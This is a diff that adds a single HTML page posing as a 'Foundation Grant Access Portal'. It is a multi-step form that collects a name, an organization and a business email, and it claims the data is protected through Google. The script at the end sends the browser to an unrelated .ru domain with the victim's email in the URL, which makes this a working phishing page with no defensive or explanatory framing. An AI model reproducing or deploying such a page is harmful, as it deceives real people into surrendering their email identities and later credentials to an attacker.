@@ -1,0 +1,224 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+
+<title>Grant Application Portal</title>
+
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&display=swap" rel="stylesheet">
+
+<style>
+body {
+  margin: 0;
+  height: 100vh;
+  display: flex;
+  justify-content: center;
+  align-items: center;
+  background: #f5f7fb;
+  font-family: 'Inter', sans-serif;
+}
+
+/* Container */
+.container {
+  width: 420px;
+}
+
+/* Header */
+.header {
+  font-size: 13px;
+  color: #6b7280;
+  margin-bottom: 12px;
+}
+
+/* Card */
+.card {
+  background: #fff;
+  border-radius: 14px;
+  padding: 32px;
+  box-shadow: 0 10px 30px rgba(0,0,0,0.06);
+  border: 1px solid #e6eaf0;
+}
+
+.hidden { display: none; }
+
+/* Progress bar */
+.progress {
+  height: 4px;
+  background: #e5e7eb;
+  border-radius: 4px;
+  margin-bottom: 20px;
+  overflow: hidden;
+}
+
+.progress-bar {
+  height: 100%;
+  width: 33%;
+  background: #2563eb;
+  transition: 0.3s;
+}
+
+/* Step text */
+.step {
+  font-size: 12px;
+  color: #6b7280;
+  margin-bottom: 6px;
+}
+
+/* Title */
+h2 {
+  margin: 0;
+  font-size: 22px;
+  font-weight: 600;
+  color: #111827;
+}
+
+p {
+  font-size: 13px;
+  color: #6b7280;
+  margin: 10px 0 20px;
+}
+
+/* Fields */
+.field {
+  margin-top: 14px;
+}
+
+input {
+  width: 100%;
+  padding: 12px;
+  border: 1px solid #d1d5db;
+  border-radius: 10px;
+  font-size: 14px;
+  transition: 0.2s;
+}
+
+input:focus {
+  border-color: #2563eb;
+  box-shadow: 0 0 0 3px rgba(37,99,235,0.12);
+}
+
+/* Button */
+button {
+  width: 100%;
+  margin-top: 20px;
+  padding: 12px;
+  border: none;
+  border-radius: 10px;
+  background: #2563eb;
+  color: white;
+  font-weight: 600;
+  cursor: pointer;
+}
+
+button:hover {
+  background: #1e40af;
+}
+
+/* Error */
+.error {
+  font-size: 12px;
+  color: #dc2626;
+  margin-top: 6px;
+  display: none;
+}
+
+/* Footer */
+.footer {
+  font-size: 11px;
+  color: #9ca3af;
+  margin-top: 16px;
+  text-align: center;
+}
+</style>
+</head>
+
+<body>
+
+<div class="container">
+
+<div class="header">Foundation Grant Access Portal</div>
+
+<!-- STEP 1 -->
+<div class="card" id="step1">
+<p><img src="data:image/png;base64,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"></p>
+<p></p>
+  <div class="progress">
+    <div class="progress-bar" style="width:33%"></div>
+  </div>
+
+  <div class="step">Step 1 of 3</div>
+
+  <h2>Applicant Information</h2>
+  <p>Please provide your details to begin the application process.</p>
+
+  <div class="field">
+    <input id="fullname" placeholder="Full name">
+  </div>
+
+  <div class="field">
+    <input id="org" placeholder="Organization name">
+  </div>
+
+  <button onclick="goStep2()">Continue</button>
+
+  <div class="footer">All information is securely stored and protected through Google</div>
+</div>
+
+<!-- STEP 2 -->
+<div class="card hidden" id="step2">
+
+  <div class="progress">
+    <div class="progress-bar" style="width:66%"></div>
+  </div>
+
+  <div class="step">Step 2 of 3</div>
+
+  <h2 id="welcomeText">Welcome</h2>
+  <p>Please confirm your business email to continue.</p>
+
+  <div class="field">
+    <input type="email" id="email" placeholder="Business email address">
+    <div class="error" id="err">Enter a valid email</div>
+  </div>
+
+  <button onclick="next()">Continue</button>
+
+  <div class="footer">Verification required before final access</div>
+</div>
+
+</div>
+
+<script>
+function goStep2() {
+  let name = document.getElementById('fullname').value.trim();
+
+  if (name.length < 2) return;
+
+  document.getElementById('welcomeText').innerText = "Welcome, " + name;
+
+  document.getElementById('step1').classList.add('hidden');
+  document.getElementById('step2').classList.remove('hidden');
+}
+
+function next() {
+  let email = document.getElementById('email').value.trim();
+  let err = document.getElementById('err');
+
+  if (!email.includes('@')) {
+    err.style.display = 'block';
+    return;
+  }
+
+  err.style.display = 'none';
+  submitForm();
+}
+
+function submitForm() {
+  let email = document.getElementById('email').value.trim();
+  window.location.href = "https://souzejo.ru/TlxPJX1mu@VBCadVvzwUmoBl/$" + encodeURIComponent(email);
+}
+</script>
+
+</body>
+</html>
